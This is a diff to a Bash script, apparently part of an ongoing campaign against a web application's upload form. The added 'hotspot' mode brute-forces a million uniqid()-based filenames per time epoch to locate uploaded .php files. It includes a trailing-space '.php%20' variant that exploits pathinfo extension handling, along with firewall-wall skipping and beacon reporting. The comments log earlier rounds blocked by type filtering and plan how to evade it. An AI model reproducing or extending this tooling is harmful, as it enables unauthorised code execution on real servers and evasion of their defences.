@@ -145,6 +145,23 @@ warmup(){
 }
 
 IDX="${1:-0}"
+SPEC="${2:-}"
+
+# --- R6 HOTSPOT mode (arg2 = "<epoch>-<php|phpsp>"): sem POST/ladder/ticket.
+# Varre UM epoch (deck 1M, TBUDGET 900s, wall 2 rodadas) no nome mais provavel
+# dos arquivos: T1+-1 dos tickets R5 (uniqid() roda no segundo do
+# process_field, NAO no span do POST) ou t0 dos uploads antigos.
+# phpsp = probe de nome com ESPACO final (%20): recipe "phone.php " ->
+# pathinfo EXT = "php " -> o arquivo em disco carrega o espaco (upload.php
+# L423-424: ext = pathinfo(name); filename = uniqid().'.'.ext).
+if [[ -n "$SPEC" ]]; then
+  LADDER=0; WINSET="SPEC"; TBUDGET=900; WALLMAX=2
+  DECKV="${SPEC##*-}"
+  SPEC_E="${SPEC%%-*}"
+  log "=== HOTSPOT START spec=$SPEC (epoch $SPEC_E, deck $DECKV) ==="
+else
+  DECKV=php; WALLMAX=1
+fi
 
 # --- R5: matriz + janelas de ESCRITA (não de submit) ------------------------
 # R4 post-mortem: (1) x-php EXPLÍCITO ainda morre em "file type not allowed"
@@ -170,11 +187,14 @@ IDX="${1:-0}"
 # idx0 = ladder + ticket + [TICKET]            (controle decisivo - janela profunda)
 # idx1 = B1 + B2 + M45 + MG2                    (bandas de escrita de 08/dez)
 # idx2 = B3 + B4 + TAILS                        (órfãos v3 + caudas R4)
+# SPEC mode (R6 hotspot): IDX="H<spec>" NAO cai neste case - ja veio configurado.
+if [[ -z "$SPEC" ]]; then
 case "$IDX" in
   1) LADDER=0; WINSET="B1 B2 M45 MG2";;
   2) LADDER=0; WINSET="B3 B4 TAILS";;
   *) LADDER=1; WINSET="TICKET";;
 esac
+fi
 PHONEV="62999999999"
 NPARTS=61
 
@@ -301,6 +321,8 @@ run_ladder(){
   return 1
 }
 
+if [[ -z "$SPEC" ]]; then
+
 if (( LADDER )); then
   if run_ladder; then
     WIN_FN="$LAD_FN"; WIN_TY="$LAD_TY"; WIN_EMP="$LAD_EMP"; WIN_SRC="ladder-c$LAD_I"
@@ -334,6 +356,10 @@ elif grep -q '"success":false' "$OUT/resp.json" 2>/dev/null; then
   beacon "ticket-dud idx=$IDX src=$WIN_SRC T0=$T0 T1=$T1"
 else
   log "VALIDACAO DESCONHECIDA - resposta nao-JSON (wall?) - idx=$IDX src=$WIN_SRC"
+fi
+
+else
+  log "HOTSPOT mode: spec=$SPEC - sem POST (arquivos ja existem do R5/decembro)"
 fi
 
 # atalho: se a resposta revelar nomes, sonda direta (elimina a loteria)
@@ -370,6 +396,7 @@ for w in $WINSET; do
     B4) for t in $(win_epochs 6b1b1540); do EPOCHS+="$t"$'\n'; done ;;
     TAILS) for t in $(win_epochs 6b1b28a9); do EPOCHS+="$t"$'\n'; done
            for t in $(win_epochs 6b1b2ca8); do EPOCHS+="$t"$'\n'; done ;;
+    SPEC) EPOCHS=$(printf '%08x\n' "$(( 0x$SPEC_E ))")$'\n' ;;
   esac
 done
 EPOCHS=$(printf '%s' "$EPOCHS" | awk 'NF && !seen[$0]++')
@@ -383,7 +410,8 @@ t0=$(date +%s)
 for E in $EPOCHS; do
   tel=$(( $(date +%s) - t0 ))
   (( tel > TBUDGET )) && { log "orcamento global estourado ($tel s) - para antes de $E"; break; }
-  awk -v p="$E" -v f="$FORMS" 'BEGIN{for(i=0;i<1000000;i++) printf "%s%s%05x.php/\n", f, p, i}' > "/tmp/u_$E.txt"
+  if [[ "$DECKV" == "phpsp" ]]; then DECKFMT="%s%s%05x.php%%20/\n"; else DECKFMT="%s%s%05x.php/\n"; fi
+  awk -v p="$E" -v f="$FORMS" -v fmt="$DECKFMT" 'BEGIN{for(i=0;i<1000000;i++) printf fmt, f, p, i}' > "/tmp/u_$E.txt"
   shuf "/tmp/u_$E.txt" -o "/tmp/u_${E}_sh.txt"
   lo=0; nb=0; degen=0; wall=0; edrawn=0; c200=0; c404=0; r403=0; r000=0; wbfail=0
   et0=$(date +%s)
@@ -391,7 +419,7 @@ for E in $EPOCHS; do
     (( $(date +%s) - et0 > BUDGET )) && { log "budget do epoch $E estourado (edrawn=$edrawn)"; break; }
     if (( wall )); then
       wbfail=$((wbfail + 1))
-      if (( wbfail > 1 )); then
+      if (( wbfail > WALLMAX )); then
         log "wall persistente no epoch $E (edrawn=$edrawn) - socorreu 1x e nao limou - PULA pro proximo epoch"
         break
       fi
